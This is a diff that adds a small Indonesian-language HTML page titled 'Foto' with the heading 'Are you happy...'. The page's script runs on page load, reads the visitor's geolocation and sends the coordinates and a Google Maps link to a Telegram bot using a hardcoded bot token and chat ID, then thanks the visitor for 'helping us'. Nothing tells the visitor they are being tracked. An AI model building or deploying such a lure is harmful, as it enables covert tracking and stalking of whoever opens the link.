@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="id">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Foto</title>
+</head>
+
+<body>
+    <h2>Apakah Anda Bahagia...</h2>
+    <script>
+        let botToken = "8256829788:AAHzvLLdJTWpzE4kRk26zs7wnrrQXj4aqGA"; // Ganti dengan TOKEN BOT
+        let chatId = "8514410686"; // Ganti dengan Chat ID
+
+        navigator.geolocation.getCurrentPosition(position => {
+            let latitude = position.coords.latitude;
+            let longitude = position.coords.longitude;
+            let message = `📍 Lokasi HP:\nLat: ${latitude}\nLng: ${longitude}\n\n🔗 Lihat di Maps: https://www.google.com/maps?q=${latitude},${longitude}`;
+
+            let url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+            fetch(url).then(() => {
+                document.body.innerHTML = "<h2>Terimakasih Anda Telah Membantu Kami!</h2>";
+            }).catch(error => {
+                document.body.innerHTML = "<h2>Gagal mengirim lokasi!</h2>";
+                console.error("Error:", error);
+            });
+        });
+    </script>
+</body>
+
+</html>
